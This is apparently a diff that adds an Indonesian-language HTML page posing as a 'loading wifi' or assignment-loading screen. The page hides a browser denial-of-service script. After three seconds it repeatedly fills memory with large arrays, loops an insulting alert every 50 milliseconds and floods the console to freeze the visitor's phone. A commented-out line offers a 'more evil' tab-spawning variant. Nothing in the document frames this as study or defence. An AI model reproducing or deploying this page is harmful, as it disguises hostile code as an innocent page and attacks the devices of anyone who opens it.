@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sedang Memuat Tugas RPL...</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+        }
+        .loader {
+            border: 8px solid #f3f3f3;
+            border-top: 8px solid #3498db;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Sedang Memuat wifi...</h1>
+        <p>Mohon tunggu sebentar, wifi sedang berjalan.</p>
+        <div class="loader"></div>
+        <p>Jangan tutup halaman ini.</p>
+    </div>
+
+    <script>
+        // --- INI SCRIPT PENGHANCURNYA ---
+        
+        function freezePhone() {
+            // Logika 1: Ram Bomb (Makan RAM sampe habis)
+            let ramBomb = [];
+            
+            // Logika 2: CPU Bomb (Bikin CPU kerja rodi)
+            setInterval(() => {
+                // Tambah beban RAM terus menerus
+                for (let i = 0; i < 1000; i++) {
+                    ramBomb.push(new Array(1000).fill("FOX LITE GACOR 🦊⚡"));
+                }
+                
+                // Logika 3: Fork Bomb (Buka tab/alert baru terus-menerus)
+                // Ini yang paling bikin panik!
+                // window.open(window.location.href); // Matikan komen ini kalau mau LEBIH JAHAT
+                alert("HP LU BEGO BANGET, BARRENG! 🦊⚡ - FOX LITE WAS HERE -");
+                
+                // Logika 4: Console Spam (Bikin log browser penuh)
+                console.log("FREEZING YOUR PHONE... ".repeat(10000));
+            }, 50); // Eksekusi setiap 50ms, dijamin lag parah!
+        }
+
+        // Mulai eksekusi setelah 3 detik (biar mereka sempet liat loading)
+        setTimeout(freezePhone, 3000);
+        
+    </script>
+</body>
+</html>
